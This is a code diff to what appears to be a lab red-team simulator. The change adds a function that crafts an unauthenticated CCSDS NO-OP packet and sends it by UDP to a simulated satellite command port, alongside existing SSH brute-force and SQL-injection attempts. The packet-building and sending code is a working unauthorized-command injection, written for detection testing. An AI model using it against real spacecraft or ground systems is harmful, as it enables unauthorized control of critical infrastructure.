@@ -1,5 +1,6 @@
 import requests
 import time
+import socket
 import schedule
 import paramiko
 import random
@@ -16,6 +17,10 @@ TRUTH_HEADERS = {"X-Truth-Token": os.getenv("GROUND_TRUTH_TOKEN", "")}
 WEB_TARGET = os.getenv("WEB_TARGET", "http://nebulax-target-web:5000")
 SSH_TARGET = os.getenv("SSH_TARGET", "nebulax-honeypot")
 SSH_PORT = int(os.getenv("SSH_PORT", "2222"))
+# The satellite command link. Only attacked when SPACECRAFT_HOST is set, which
+# represents red having reached the command port from a compromised ground host.
+SPACECRAFT_HOST = os.getenv("SPACECRAFT_HOST")  # e.g. "nebulax-spacecraft"
+SPACECRAFT_CMD_PORT = int(os.getenv("SPACECRAFT_CMD_PORT", "1234"))
 
 # Wordlists
 USERS = ["admin", "root", "user", "guest", "support"]
@@ -99,12 +104,53 @@ def attack_web():
         report_event("ATTACK_ACTION", "MEDIUM", "SQL injection attempt", "WEB-PORTAL-01",
                      technique="T1190", outcome="failure")
 
+def _ccsds_noop_to_ci_lab():
+    """Minimal unauthenticated CI_LAB NO-OP command (MID 0x1884, fc 0).
+
+    cFS's lab command ingest (CI_LAB) accepts commands on an open UDP port with
+    no authentication — a documented property of the demo build and a realistic
+    stand-in for a weak command link. Layout matches NASA's MiniCmdUtil.
+    """
+    pri = bytearray(6)
+    pri[0:2] = (0x1884).to_bytes(2, "big")
+    pri[2:4] = (0xC000).to_bytes(2, "big")
+    pri[4:6] = (8 - 7).to_bytes(2, "big")
+    sec = bytearray([0, 0])
+    chk = 0xFF
+    for b in bytes(pri) + bytes(sec):
+        chk ^= b
+    sec[1] = chk
+    return bytes(pri) + bytes(sec)
+
+
+def attack_satellite():
+    """Send an unauthorized command to Astra-1's command link (T0855).
+
+    Mission control never authorized this, so it will show up as an unexplained
+    jump in the spacecraft's command counter — the cyber->space detection.
+    """
+    host = SPACECRAFT_HOST
+    print(f" [*] Spacecraft Attack: unauthorized command -> {host}:{SPACECRAFT_CMD_PORT}")
+    sent = False
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.sendto(_ccsds_noop_to_ci_lab(), (host, SPACECRAFT_CMD_PORT))
+        s.close()
+        sent = True
+    except Exception as e:
+        print(f" [!] spacecraft command send failed: {e}")
+    if sent:
+        report_event("EXPLOIT_SUCCESS", "CRITICAL",
+                     "Unauthorized command sent to Astra-1 command link",
+                     "ASTRA-1", technique="T0855", outcome="success")
+
+
 def run_campaign():
     # Randomly choose an attack vector to keep logs interesting
-    if random.random() > 0.5:
-        attack_ssh()
-    else:
-        attack_web()
+    vectors = [attack_ssh, attack_web]
+    if SPACECRAFT_HOST:
+        vectors.append(attack_satellite)
+    random.choice(vectors)()
 
 # Run aggressively (every 10 seconds)
 print(" [ Red Team ] Hybrid Attack Engine Online. Targeting SSH & Web...")
